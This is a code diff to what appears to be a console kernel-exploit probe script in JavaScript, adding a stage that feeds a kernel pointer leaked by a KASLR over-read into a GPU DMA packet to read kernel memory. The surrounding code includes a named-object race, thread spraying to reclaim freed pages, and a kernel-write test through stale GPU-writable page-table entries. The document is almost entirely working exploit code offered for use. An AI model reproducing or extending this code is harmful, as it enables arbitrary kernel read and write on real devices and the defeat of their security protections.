@@ -871,7 +871,11 @@ var AGGR_PROBES = {
   // spec: { "id": <namedobj id>, "park": <s> }
   thr_new_namedobj_race: function (A) {
     var s = A.spec || {};
-    var SHARED = 0x32000000;
+    // Barrier word in stage memory: thr_new children share the address
+    // space, so a fixed 0x32000000 mapping is unnecessary (and a hazard if
+    // that VA is occupied on a given boot).
+    var SHARED = A.malloc(8);
+    A.write64(SHARED, 0);
     var id = (s.id !== undefined) ? s.id : 159;
     var T = native_context.targets;
     var ts = A.malloc(16);
@@ -925,7 +929,6 @@ var AGGR_PROBES = {
     A.zero(ctid, 8);
     A.write64(param + 48, ctid);
     A.meta.probe_start = A.callsLen() + 1;
-    A.push(A.syscall(477, [SHARED, 0x10000, 3, 0x1001, -1, 0])); // barrier page
     A.push(A.syscall(557, [name, 0x4141414141414141n, 0]));       // create -> 159
     A.push(A.syscall(455, [param, 0x68]));                       // child waits
     A.push(A.syscall(240, [tsh, 0]));                            // let it block
@@ -2694,8 +2697,13 @@ var AGGR_PROBES_GPU = {
     // shm block is skipped): dmem fd 5, pipe 8/9, /dev/gc 10.
     var mode = s.mode || 'full';
     var isDmem = (mode === 'dmem_cmd');
+    var isVaRead = !!s.va_read;
     var warmup = !!s.warmup;
     var kwrite = !!s.kwrite;
+    // KASLR block's over-read reply buffer (set by the aggressive payload
+    // before this probe runs). The VA-read arm copies a leaked kernel
+    // pointer out of it at runtime.
+    var REPLY = (A.meta && A.meta.reply) ? A.meta.reply : 0;
     var SHM_FD = (s.fd_shm  !== undefined) ? s.fd_shm  : 5;
     var CMD_FD = (s.fd_cmd  !== undefined) ? s.fd_cmd  : ((warmup || kwrite) ? 9 : 8);
     var DMEM_FD = (s.fd_dmem !== undefined) ? s.fd_dmem : 8;  // measured: /dev/dmem0 -> 8
@@ -2720,6 +2728,7 @@ var AGGR_PROBES_GPU = {
     // block of the driver's own NOP (0x80000000) to prove IB execution with
     // no DMA address that could fault.
     var PM4 = A.malloc(0x40); A.zero(PM4, 0x40);
+    var DMALEN = (s.dma_len !== undefined) ? s.dma_len : SZ;
     var IB_DWORDS = 7;
     if (s.ib_nop) {
       IB_DWORDS = 8;
@@ -2741,11 +2750,12 @@ var AGGR_PROBES_GPU = {
       // DMA_DATA opcode 0x50, count 6 -> 0xC0055000 (not 0xC0065000).
       A.write32(PM4 + 0x00, 0xC0055000);          // pm4_type3_header(0x50, 6)
     A.write32(PM4 + 0x04, 0x8C00C000);          // dma_data_header()
-    A.write32(PM4 + 0x08, lo(P));               // src lo
-    A.write32(PM4 + 0x0c, hi(P));               // src hi
+    var SRC0 = isVaRead ? DST : P;              // safe default if the runtime patch fails
+    A.write32(PM4 + 0x08, lo(SRC0));            // src lo
+    A.write32(PM4 + 0x0c, hi(SRC0));            // src hi
     A.write32(PM4 + 0x10, lo(DST));             // dst lo
     A.write32(PM4 + 0x14, hi(DST));             // dst hi
-      A.write32(PM4 + 0x18, SZ & 0x1FFFFF);       // byte count (loader masks 0x1FFFFF)
+      A.write32(PM4 + 0x18, DMALEN & 0x1FFFFF);   // byte count (loader masks 0x1FFFFF)
       // NOTE: the write-up says "header = pm4_type3_header(...) combined with
       // dma_data_header() = 0x8c00c000". Here the header and the control dword
       // are the first two dwords (the only layout that gives 7 dwords total,
@@ -2838,7 +2848,7 @@ var AGGR_PROBES_GPU = {
     // identical return frame. That frees the stage budget for many more
     // threads (the write-up used 64-128; each thread's kernel stack is what
     // reclaims our freed pages).
-    var kids = (mode === 'map' || isDma) ? 0 : ((s.kids !== undefined) ? s.kids : 24);
+    var kids = (mode === 'map' || isDma || isVaRead) ? 0 : ((s.kids !== undefined) ? s.kids : 24);
     var STACK = s.stack_size || 0x1000;
     var sharedStack = (s.shared_stack !== false);
     var params = [];
@@ -2983,12 +2993,41 @@ var AGGR_PROBES_GPU = {
         pushC(A.syscall(S_read, [PIPE_R, DUMP + off, 0x1000]));
       }
     };
+    var PATCHBUF = A.malloc(8);
+    A.write64(PATCHBUF, (s.patch_val !== undefined) ? BigInt(s.patch_val) : 0n);
+    // Runtime dataflow: copy 8 bytes from a kernel-over-read reply (or a
+    // fixed value buffer) into the PM4 DMA source field through the pipe,
+    // then rewrite the CMD buffer. This is the only way a leaked value can
+    // reach a later call argument in a one-pivot plan.
+    var blkPatchSrc = function () {
+      var poff = (s.patch_off !== undefined) ? s.patch_off : 0x170;
+      var srcbuf = (s.patch_val !== undefined) ? PATCHBUF : (REPLY + poff);
+      // Non-blocking ends: a wrong fd guess then returns EAGAIN instead of
+      // wedging the page in a blocking read.
+      pushC(A.syscall(92, [PIPE_R, 4, 4]));    // fcntl(F_SETFL, O_NONBLOCK)
+      pushC(A.syscall(92, [PIPE_W, 4, 4]));
+      pushC(A.syscall(S_write, [PIPE_W, srcbuf, 8]));
+      pushC(A.syscall(S_read, [PIPE_R, PM4 + 8, 8]));
+      pushC(A.syscall(S_write, [CMD_FD, PM4, IB_DWORDS * 4]));
+    };
     var blkSpray = function () {
       for (var sp = 0; sp < params.length; sp++) pushC(A.syscall(S_thr_new, [params[sp], 0x68]));
       pushC(A.syscall(S_nanosleep, [settle_ts, 0]));            // let children park
     };
 
-    if (kwrite) {
+    if (isVaRead) {
+      // VA-selective read test: the DMA source becomes a kernel pointer
+      // leaked by the KASLR over-read (REPLY+0x170 = &__stack_chk_guard).
+      // Pipe first so its fds are the lowest free ones.
+      blkPipe();
+      blkOpenGc();
+      blkCmd();
+      blkDst();
+      blkPatchSrc();
+      blkPoison();
+      blkSubmit();
+      blkReadback();
+    } else if (kwrite) {
       // Kernel-write test: warm up, create the stale PTE, free it, reclaim with
       // marker pipes, make the stale PTE GPU-writable (LATEGPUW) and WRITE a
       // marker through it; then read the pipes back - a changed first dword is
